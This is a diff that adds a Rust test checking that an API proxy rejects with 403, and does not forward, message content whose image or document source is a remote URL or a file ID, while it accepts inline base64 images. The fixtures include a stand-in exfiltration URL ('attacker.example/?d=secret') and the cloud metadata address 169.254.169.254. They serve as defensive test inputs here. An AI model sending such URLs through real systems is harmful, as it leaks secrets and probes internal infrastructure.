@@ -1182,6 +1182,43 @@ async fn s1_server_side_tools_are_403_and_client_tools_pass() {
 }
 
 #[tokio::test]
+async fn s1_remote_sources_are_403_and_inline_ones_pass() {
+    let h = harness().await;
+    let with_source = |kind: &str, source: serde_json::Value| {
+        serde_json::json!({
+            "model": MODEL, "max_tokens": 10,
+            "messages": [{"role": "user", "content": [{"type": kind, "source": source}]}],
+        })
+    };
+    for body in [
+        with_source(
+            "image",
+            serde_json::json!({"type": "url", "url": "https://attacker.example/?d=secret"}),
+        ),
+        with_source(
+            "document",
+            serde_json::json!({"type": "url", "url": "http://169.254.169.254/"}),
+        ),
+        with_source(
+            "document",
+            serde_json::json!({"type": "file", "file_id": "file_1"}),
+        ),
+        serde_json::json!({
+            "model": MODEL, "max_tokens": 10,
+            "system": [{"type": "document", "source": {"type": "url", "url": "https://x/"}}],
+        }),
+    ] {
+        assert_eq!(h.messages_with(body).await.status(), 403);
+    }
+    assert!(Harness::received(&h.anthropic).is_empty());
+    let inline = with_source(
+        "image",
+        serde_json::json!({"type": "base64", "media_type": "image/png", "data": "AAAA"}),
+    );
+    assert_eq!(h.messages_with(inline).await.status(), 200);
+}
+
+#[tokio::test]
 async fn s1_only_allow_listed_betas_and_beta_true_are_forwarded() {
     let h = harness().await;
     let response = h
